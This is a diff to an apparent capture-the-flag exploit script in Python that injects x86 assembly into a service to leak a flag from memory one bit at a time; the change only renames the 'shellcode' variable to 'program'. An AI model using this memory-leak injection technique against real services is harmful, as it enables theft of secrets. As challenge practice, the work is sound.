@@ -23,7 +23,7 @@ def leak_byte(offset):
                 continue
             flag_addr = U(line[-4:])
 
-            shellcode = asm('''
+            program = asm('''
                 mov   eax,        0x%08x
                 mov   ebx,        0x00000000
                 test  byte [eax], 0x%02x
@@ -33,7 +33,7 @@ def leak_byte(offset):
             ''' % (flag_addr + offset, 1 << bit))
 
             f.until('LOAD PROGRAM\n')
-            f.write(P32(len(shellcode)) + shellcode, echo=False)
+            f.write(P32(len(program)) + program, echo=False)
 
             try:
                 f.until('THANK YOU\n')
